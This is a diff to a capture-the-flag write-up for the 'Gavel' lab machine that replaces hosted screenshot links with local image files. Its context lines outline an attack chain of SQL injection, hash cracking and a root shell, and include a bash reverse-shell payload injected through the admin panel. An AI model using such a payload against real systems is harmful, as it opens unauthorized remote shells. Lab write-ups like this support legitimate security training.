@@ -57,7 +57,7 @@ Service Info: Host: gavel.htb; OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 ### PORT 80 HTTP
 
-![Gavel screenshot 1](https://app.notion.com/signed/attachment%3A7dfda325-14fd-4980-a571-02a2e6df931d%3Aimage.png?table=block&id=2bece541-ac89-801c-8291-ecff9d50273d&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 1](gavel-01.png)
 
 - Login
 - Register
@@ -66,7 +66,7 @@ Service Info: Host: gavel.htb; OS: Linux; CPE: cpe:/o:linux:linux_kernel
 
 ### Register page
 
-![Gavel screenshot 2](https://app.notion.com/signed/attachment%3A733bd555-b56f-453e-afd6-e3b2c7a9cf3f%3Aimage.png?table=block&id=2bece541-ac89-80f5-9387-d37c4c619868&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 2](gavel-02.png)
 
 ### Dirseach
 
@@ -157,9 +157,9 @@ ________________________________________________
 
 ### Git Dump
 
-![Gavel screenshot 3](https://app.notion.com/signed/attachment%3A72c9dc1b-7353-4e10-8dbb-a82e09bf18aa%3Aimage.png?table=block&id=2bece541-ac89-8048-84e6-f93399aa9b6d&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 3](gavel-03.png)
 
-![Gavel screenshot 4](https://app.notion.com/signed/attachment%3A5bba1fa8-1018-4e02-9cfb-ea235a283363%3Aimage.png?table=block&id=2bece541-ac89-8027-bf7a-c510c847cd64&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 4](gavel-04.png)
 
 - Email: sado@gavel.com
 
@@ -167,9 +167,9 @@ ________________________________________________
 
 ### PDO Prepared SQLI
 
-![Gavel screenshot 5](https://app.notion.com/signed/attachment%3Aac54261d-bafc-4d5c-8199-80e029e1849c%3Aimage.png?table=block&id=2bece541-ac89-80b6-86f6-ea377f5ce65b&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 5](gavel-05.png)
 
-![Gavel screenshot 6](https://app.notion.com/signed/attachment%3Ad9eb7604-7b14-4831-9294-853a76846f28%3Aimage.png?table=block&id=2bece541-ac89-80cc-aca0-cfe20830ff01&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 6](gavel-06.png)
 
 ## John crack the Hash
 
@@ -191,7 +191,7 @@ Session completed.
 
 ### Admin Panel
 
-![Gavel screenshot 7](https://app.notion.com/signed/attachment%3A0cc75059-74d7-49a0-8140-586a030725fd%3Aimage.png?table=block&id=2bece541-ac89-806d-8acc-d9c0bcb44073&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 7](gavel-07.png)
 
 ```text
 system("bash -c 'bash -i >& /dev/tcp/$bidder/4444 0>&1'"); return true;
@@ -378,7 +378,7 @@ EOF
 
 ### Shell as root
 
-![Gavel screenshot 8](https://app.notion.com/signed/attachment%3Aad08aa4c-3e35-4b5b-9d76-dac78f711bc9%3Aimage.png?table=block&id=2bfce541-ac89-8057-89ad-d0067911b935&spaceId=b604bca9-3474-41ac-8989-56463bc4612f&cache=v2&imgBuildSrc=get_file_download_urls)
+![Gavel screenshot 8](gavel-08.png)
 
 PWNED!!
 
